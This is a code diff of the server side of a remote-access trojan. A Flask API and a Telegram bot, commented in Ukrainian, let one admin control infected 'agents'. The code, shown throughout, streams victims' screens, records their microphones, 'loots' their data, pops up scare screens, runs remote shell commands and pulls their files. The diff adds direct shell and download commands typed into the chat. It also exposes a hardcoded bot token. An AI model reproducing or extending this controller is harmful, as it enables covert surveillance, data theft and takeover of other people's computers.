@@ -1,4 +1,4 @@
-import os, time, uuid, json, threading, base64, io
+import os, time, uuid, json, threading, base64
 from flask import Flask, request, jsonify
 import telebot
 from telebot import types
@@ -9,20 +9,17 @@ TOKEN = "super-secret-123"
 AGENTS = {}
 STREAMS = {}
 LOCK = threading.Lock()
+DL_STATE = {}
+LAST_AGENT = {}
 
 BOT_TOKEN = "9035076175:AAELewbggE44sq9-YSlWSkxMU3GQcX4OM9o"
 ADMIN_ID = 1808166954 
 bot = telebot.TeleBot(BOT_TOKEN)
 
-DL_STATE = {}
+def is_admin(msg): return msg.from_user.id == ADMIN_ID
 
-def is_admin(msg):
-    return msg.from_user.id == ADMIN_ID
+def auth(req): return req.headers.get("X-Token") == TOKEN or req.args.get("token") == TOKEN
 
-def auth(req):
-    return req.headers.get("X-Token") == TOKEN or req.args.get("token") == TOKEN
-
-# --- FLASK API ДЛЯ АГЕНТІВ ---
 @app.route("/api/register", methods=["POST"])
 def register():
     if not auth(request): return "", 401
@@ -98,13 +95,26 @@ def get_stream(aid):
 @app.route("/")
 def index(): return "Panel is running!"
 
-# --- ЛОГІКА БОТА ---
+# --- БОТ ---
 @bot.message_handler(commands=['start'])
 def start(message):
     if not is_admin(message): return
     markup = types.ReplyKeyboardMarkup(resize_keyboard=True)
     markup.add("📋 Список ПК", "🔄 Оновити")
     bot.send_message(message.chat.id, "Сутенер на зв'язку. Обирай дію:", reply_markup=markup)
+
+# Обробка текстових команд прямо з чату
+@bot.message_handler(func=lambda msg: msg.text.startswith('shell:') or msg.text.startswith('dl:'))
+def handle_direct_cmd(message):
+    if not is_admin(message): return
+    aid = LAST_AGENT.get(ADMIN_ID)
+    if not aid:
+        bot.send_message(message.chat.id, "Спочатку вибери агента через '📋 Список ПК'")
+        return
+    
+    with LOCK:
+        if aid in AGENTS: AGENTS[aid]["queue"].append(message.text)
+    bot.send_message(message.chat.id, f"Команду відправлено агенту.")
 
 @bot.message_handler(func=lambda msg: msg.text in ["📋 Список ПК", "🔄 Оновити"])
 def list_agents(message):
@@ -129,23 +139,19 @@ def list_agents(message):
 def agent_menu(call):
     if call.from_user.id != ADMIN_ID: return
     aid = call.data.split("_")[1]
+    LAST_AGENT[ADMIN_ID] = aid
     markup = types.InlineKeyboardMarkup()
     markup.add(types.InlineKeyboardButton("🖥 Екран", callback_data=f"scr_{aid}"), types.InlineKeyboardButton("🎤 Мікрофон", callback_data=f"mic_{aid}"))
     markup.add(types.InlineKeyboardButton("📦 Злити дані", callback_data=f"loot_{aid}"), types.InlineKeyboardButton("💀 Скрімер", callback_data=f"scream_{aid}"))
     markup.add(types.InlineKeyboardButton("💻 Shell", callback_data=f"sh_{aid}"))
-    bot.edit_message_text(f"Агент {aid[:8]}... Обери дію:", call.message.chat.id, call.message.message_id, reply_markup=markup)
+    bot.edit_message_text(f"Обрано агента {aid[:8]}...\nТепер можеш писати команди прямо в чат (наприклад: shell:whoami або dl:C:\\file.txt)", call.message.chat.id, call.message.message_id, reply_markup=markup)
 
-@bot.callback_query_handler(func=lambda call: call.data.startswith(("scr_", "mic_", "loot_", "sh_", "scream_")))
+@bot.callback_query_handler(func=lambda call: call.data.startswith(("scr_", "mic_", "loot_", "scream_")))
 def action_handler(call):
     if call.from_user.id != ADMIN_ID: return
     parts = call.data.split("_")
     action = parts[0]
     aid = parts[1]
-    
-    if action == "sh":
-        bot.send_message(call.message.chat.id, "Введи shell-команду:")
-        bot.register_next_step_handler(call.message, lambda msg: send_shell(msg, aid))
-        return
     
     cmd_map = {"scr": "screen_stream:", "mic": "mic:", "loot": "loot:", "scream": "popup:"}
     cmd = cmd_map.get(action, "")
@@ -159,21 +165,20 @@ def action_handler(call):
     except Exception as e:
         bot.answer_callback_query(call.id, f"Помилка: {e}")
 
-def send_shell(message, aid):
-    if message.from_user.id != ADMIN_ID: return
-    cmd = f"shell:{message.text}"
-    try:
-        with LOCK:
-            if aid in AGENTS: AGENTS[aid]["queue"].append(cmd)
-        bot.send_message(message.chat.id, "Shell-команду відправлено.")
-    except Exception as e:
-        bot.send_message(message.chat.id, f"Помилка: {e}")
+def send_stream(aid):
+    with LOCK: AGENTS[aid]["queue"].append("screen_stream:")
+    for _ in range(5):
+        time.sleep(2)
+        with LOCK: b64 = STREAMS.get(aid, {}).get("screen")
+        if b64:
+            try: bot.send_photo(ADMIN_ID, base64.b64decode(b64), disable_notification=True)
+            except: pass
+    with LOCK: AGENTS[aid]["queue"].append("stream_stop:")
 
-# --- ФОНОВІ ПОТОКИ ---
+# --- ФОНОВИЙ ПОТІК ДЛЯ РЕЗУЛЬТАТІВ ---
 def result_poller():
     while True:
-        with LOCK:
-            agents = list(AGENTS.keys())
+        with LOCK: agents = list(AGENTS.keys())
         for aid in agents:
             with LOCK:
                 a = AGENTS.get(aid)
@@ -187,7 +192,7 @@ def result_poller():
                     cmd = item.get("cmd", "")
                     
                     if "out" in data:
-                        bot.send_message(ADMIN_ID, f"`{cmd}`\n{data['out']}", parse_mode="Markdown")
+                        bot.send_message(ADMIN_ID, f"`{data['out']}`", parse_mode="Markdown")
                     elif "img" in data:
                         try: bot.send_photo(ADMIN_ID, base64.b64decode(data["img"]))
                         except: pass
@@ -219,17 +224,6 @@ def result_poller():
                             else:
                                 with LOCK: AGENTS[aid]["queue"].append(f"dl_chunk:{state['path']}|{state['offset']}|{min(1024*1024*5, state['size']-state['offset'])}")
         time.sleep(2)
-
-def send_stream(aid):
-    with LOCK: AGENTS[aid]["queue"].append("screen_stream:")
-    for _ in range(5): # Шлемо 5 скріншотів поспіль
-        time.sleep(2)
-        with LOCK:
-            b64 = STREAMS.get(aid, {}).get("screen")
-        if b64:
-            try: bot.send_photo(ADMIN_ID, base64.b64decode(b64), disable_notification=True)
-            except: pass
-    with LOCK: AGENTS[aid]["queue"].append("stream_stop:")
 
 threading.Thread(target=result_poller, daemon=True).start()
 
